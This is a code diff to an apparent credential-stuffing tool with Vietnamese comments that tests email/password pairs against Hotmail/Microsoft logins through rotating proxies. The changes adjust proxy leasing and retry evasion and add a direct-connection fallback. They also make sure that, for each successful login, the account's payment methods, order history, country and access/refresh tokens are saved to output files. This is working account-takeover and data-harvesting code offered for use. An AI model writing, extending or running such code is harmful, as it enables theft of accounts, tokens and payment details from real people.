@@ -413,12 +413,14 @@ def _rotate_login_proxy(
     idx: int,
     total_attempts: int,
     current_proxy: str | None,
+    *,
+    bad: bool = True,
 ) -> bool:
-    """Tra proxy cu kem rotate=True va cap slot/IP moi cho lan thu ke tiep."""
+    """Tra proxy cu kem bad/rotate va cap slot/IP moi cho lan thu ke tiep."""
     if proxy_client is not None and lease_holder is not None:
         if current_proxy and hasattr(proxy_client, "mark_proxy_bad"):
             proxy_client.mark_proxy_bad(current_proxy)
-        proxy_client.release_direct_lease(lease_holder[0], rotate=True)
+        proxy_client.release_direct_lease(lease_holder[0], rotate=True, bad=bad)
         new_lease = proxy_client.lease_direct_proxy()
         if new_lease is None:
             time.sleep(0.8)
@@ -475,9 +477,10 @@ def authenticate_with_retry(
     total_attempts = len(base_attempts)
     max_help_us_retries = 1
     help_us_retries = 0
-    max_network_retries = max(total_attempts, 4)
+    max_network_retries = max(total_attempts, 3)
     network_retries = 0
-    force_requests_tls = False
+    # Mac dinh dung requests.Session OpenSSL giong 4bb60ea8 de tranh loi TLS/BoringSSL proxy cua curl_cffi
+    force_requests_tls = True
     idx = 0
 
     while True:
@@ -1194,28 +1197,24 @@ def worker_main(
 
             proxy_client = _get_shared_proxy_client() if use_proxy else None
             lease_holder = [None]
+            proxy = None
             if use_proxy and proxy_client is not None:
-                lease_holder[0] = proxy_client.lease_direct_proxy()
-                if lease_holder[0] is not None:
-                    proxy = lease_holder[0]["proxy_url"]
-                else:
-                    # Neu cum docker_proxy chua co proxy song -> doi nhip ngan va thu xin lai 1 vong nua
-                    time.sleep(1.5)
+                for _p_try in range(2):
                     lease_holder[0] = proxy_client.lease_direct_proxy()
-                    proxy = lease_holder[0]["proxy_url"] if lease_holder[0] else _pick_random_proxy(runtime_config, use_proxy=True)
+                    if lease_holder[0] is not None:
+                        proxy = lease_holder[0]["proxy_url"]
+                        break
+                    if stop_event.is_set():
+                        break
+                    time.sleep(1.0)
+                if proxy is None:
+                    proxy = _pick_random_proxy(runtime_config, use_proxy=True)
             else:
                 proxy = _pick_random_proxy(runtime_config, use_proxy=use_proxy)
 
+            effective_use_proxy = bool(use_proxy and proxy is not None)
             if use_proxy and proxy is None:
-                worker_log(log_queue, worker_id, "Khong co proxy nao con song sau khi kiem tra, tam hoan tai khoan nay tranh Error.", level="WARN")
-                save_data(
-                    _format_output_entry(data, "NoLiveProxy", "Khong co proxy con song"),
-                    file_lock,
-                    runtime_config.output.stop_file,
-                    log_queue,
-                )
-                _clear_current()
-                continue
+                worker_log(log_queue, worker_id, "Tam het proxy song, chuyen sang kiem tra truc tiep tranh mat luot.", level="WARN")
 
             worker_log(log_queue, worker_id, f"DATA = {data} | PROXY = {_mask_proxy_for_log(proxy)}", level="INFO")
 
@@ -1225,11 +1224,11 @@ def worker_main(
                     password,
                     runtime_config,
                     timeout_seconds,
-                    use_proxy=use_proxy,
+                    use_proxy=effective_use_proxy,
                     preferred_proxy=proxy,
                     max_attempts=None,
-                    proxy_client=proxy_client,
-                    lease_holder=lease_holder,
+                    proxy_client=proxy_client if effective_use_proxy else None,
+                    lease_holder=lease_holder if effective_use_proxy else None,
                 )
                 if used_proxy and used_proxy != proxy:
                     worker_log(log_queue, worker_id, f"Retry login voi proxy khac: {_mask_proxy_for_log(used_proxy)}", level="INFO")
@@ -1329,74 +1328,72 @@ def worker_main(
                         _clear_current()
                         continue
 
+                    payment_info = ""
+                    payment_info_text = "Payment Methods = [] | RESULT_STATUS: FETCH_ERROR"
+                    orders_text = "Orders = []"
+                    order_market = None
+                    country = ""
+                    ok_saved = False
+                    session_ua = getattr(session, "_hotmail_ua", USER_AGENT)
+
                     try:
-                        session_ua = getattr(session, "_hotmail_ua", USER_AGENT)
-                        payment_info, payment_err = get_payment_methods(
-                            session,
-                            session_ua,
-                            timeout_seconds,
-                            email=email,
-                        )
-                        if payment_info:
-                            payment_info_text = payment_info
-                        else:
-                            payment_info_text = "Payment Methods = [] | RESULT_STATUS: FETCH_ERROR"
-                        if payment_err:
-                            worker_log(
-                                log_queue,
-                                worker_id,
-                                f"Khong lay duoc payment: {payment_err}",
-                                level="WARN",
+                        # 1. Lay Payment Methods (doc lap, loi khong lam mat token OK)
+                        try:
+                            payment_info, payment_err = get_payment_methods(
+                                session,
+                                session_ua,
+                                timeout_seconds,
+                                email=email,
                             )
+                            if payment_info:
+                                payment_info_text = payment_info
+                            if payment_err:
+                                worker_log(log_queue, worker_id, f"Khong lay duoc payment: {payment_err}", level="WARN")
+                        except Exception as exc:
+                            worker_log(log_queue, worker_id, f"Loi lay payment: {exc}", level="WARN")
 
-                        orders_text, order_market, orders_err = get_order_history(
-                            session,
-                            session_ua,
-                            timeout_seconds,
-                            email=email,
-                        )
-                        if orders_err:
-                            worker_log(
-                                log_queue,
-                                worker_id,
-                                f"Khong lay duoc order history: {orders_err}",
-                                level="WARN",
+                        # 2. Lay Order History (doc lap, loi khong lam mat token OK)
+                        try:
+                            orders_text, order_market, orders_err = get_order_history(
+                                session,
+                                session_ua,
+                                timeout_seconds,
+                                email=email,
                             )
+                            if orders_err:
+                                worker_log(log_queue, worker_id, f"Khong lay duoc order history: {orders_err}", level="WARN")
+                        except Exception as exc:
+                            worker_log(log_queue, worker_id, f"Loi lay order history: {exc}", level="WARN")
 
-                        country = resolve_account_country(
-                            email=email,
-                            access_token=access_token,
-                            payment_info=payment_info,
-                            timeout_seconds=min(5, int(timeout_seconds or 5)),
-                            session=session,
-                            order_market=order_market,
-                        )
-                        country_text = f"Country: {country}" if country else "Country: UNKNOWN"
-
-                        line = f"{data} | {country_text} | {payment_info_text} | {orders_text}"
-                        save_data(line, file_lock, runtime_config.output.ok_file, log_queue)
-                        # Ghi tokens.jsonl sau khi da lay xong Country + Payment + Orders de giu nguyen day du thong tin
-                        upsert_token_jsonl(
-                            file_path=runtime_config.output.tokens_file,
-                            account=line,
-                            access_token=access_token,
-                            refresh_token=refresh_token,
-                            client_id=runtime_config.client_id,
-                            file_lock=file_lock,
-                        )
-
-                    except Exception as exc:
-                        if stop_event.is_set():
-                            raise KeyboardInterrupt()
-                        worker_log(log_queue, worker_id, f"Loi khi lay du lieu payment: {exc}", level="ERROR")
-                        save_data(
-                            _format_output_entry(data, LOGIN_ERROR, f"Loi khi lay du lieu payment: {exc}"),
-                            file_lock,
-                            runtime_config.output.error_file,
-                            log_queue,
-                        )
-                        _clear_current()
-                        continue
+                        # 3. Xac dinh quoc gia tai khoan
+                        try:
+                            country = resolve_account_country(
+                                email=email,
+                                access_token=access_token,
+                                payment_info=payment_info,
+                                timeout_seconds=min(6, int(timeout_seconds or 6)),
+                                session=session,
+                                order_market=order_market,
+                            )
+                        except Exception as exc:
+                            worker_log(log_queue, worker_id, f"Loi lay country: {exc}", level="WARN")
+                    finally:
+                        # Luon luu OK va token ke ca khi buoc lay payment/order/country bi ngat giua chung
+                        if not ok_saved:
+                            country_text = f"Country: {country}" if country else "Country: UNKNOWN"
+                            line = f"{data} | {country_text} | {payment_info_text} | {orders_text}"
+                            save_data(line, file_lock, runtime_config.output.ok_file, log_queue)
+                            upsert_token_jsonl(
+                                file_path=runtime_config.output.tokens_file,
+                                account=line,
+                                access_token=access_token,
+                                refresh_token=refresh_token,
+                                client_id=runtime_config.client_id,
+                                file_lock=file_lock,
+                            )
+                            ok_saved = True
+                        if stop_event.is_set() and ok_saved:
+                            _clear_current()
                 finally:
                     try:
                         if session is not None:
@@ -1404,7 +1401,7 @@ def worker_main(
                     except Exception:
                         pass
                     if proxy_client is not None and lease_holder[0] is not None:
-                        proxy_client.release_direct_lease(lease_holder[0], rotate=True)
+                        proxy_client.release_direct_lease(lease_holder[0], rotate=False, bad=False)
                         lease_holder[0] = None
                     elif use_proxy and not stop_event.is_set() and (used_proxy or proxy):
                         _rotate_local_proxy_ip(used_proxy or proxy)
